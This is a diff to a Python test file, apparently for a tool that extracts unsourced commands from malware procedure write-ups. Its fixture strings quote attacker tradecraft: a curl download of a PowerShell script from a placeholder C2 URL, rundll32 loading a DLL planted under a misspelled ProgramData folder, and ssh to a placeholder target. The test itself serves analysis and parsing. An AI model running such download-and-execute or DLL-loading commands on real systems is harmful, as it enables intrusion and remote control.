@@ -724,7 +724,7 @@ def test_code_in_a_procedure_is_looked_up_in_the_steps_behaviors() -> None:
         "`curl -o C:\\Temp\\a.ps1 <C2_URL>` and start `rundll32 wsc.dll,Run`. Then run "
         "`rundll32 <DLL>,Start <A> <B> <C>`, write `C:\\ProgramData\\Intle\\wsc.dll`, `<C2_HOST>` and `cd`. "
         "Read `wsc.conf`, `wsc.conf.bak` and `wsc.dll`; run `ssh <TARGET_ADDRESS>`, `dll32 wsc.dll,Run` "
-        "and ``rundll32 `wsc.dll,Run``."
+        "and ``rundll32 `wsc.dll,Run``. Stop `ld_rundll32 wsc.dll,Run`."
     )
     assert brief_job._unsourced(procedure, [offered(1)]) == [
         "rundll32 <DLL>,Start <A> <B> <C>",
@@ -735,6 +735,7 @@ def test_code_in_a_procedure_is_looked_up_in_the_steps_behaviors() -> None:
         "ssh <TARGET_ADDRESS>",
         "dll32 wsc.dll,Run",
         "rundll32 `wsc.dll,Run",
+        "ld_rundll32 wsc.dll,Run",
     ]
 
 
@@ -748,7 +749,7 @@ def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> No
                 "title": "Start the loader (B2)",
                 "behaviors": [2],
                 "quotes": [],
-                "procedure": "As in B1, run `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```",
+                "procedure": "As in B1, run ``B1 `B2`` and `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```",
             }
         ],
         uncertainties=["B2 gives no user."],
@@ -760,9 +761,9 @@ def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> No
     (step,) = one.steps
     assert step.title == "Start the loader (B4)"
     assert step.procedure == (
-        "As in B2, run `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```"
+        "As in B2, run ``B1 `B2`` and `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```"
     )
-    assert (step.cites, step.unsourced) == ([], ["B1.exe /B2", "B2.exe"])
+    assert (step.cites, step.unsourced) == ([], ["B1 `B2", "B1.exe /B2", "B2.exe"])
     assert one.uncertainties == ["B4 gives no user."]
     assert (one.not_reproduced[0].what, one.not_reproduced[0].why) == ("B2", "B4 does it.")
     assert counted == {"relabelled": 9}
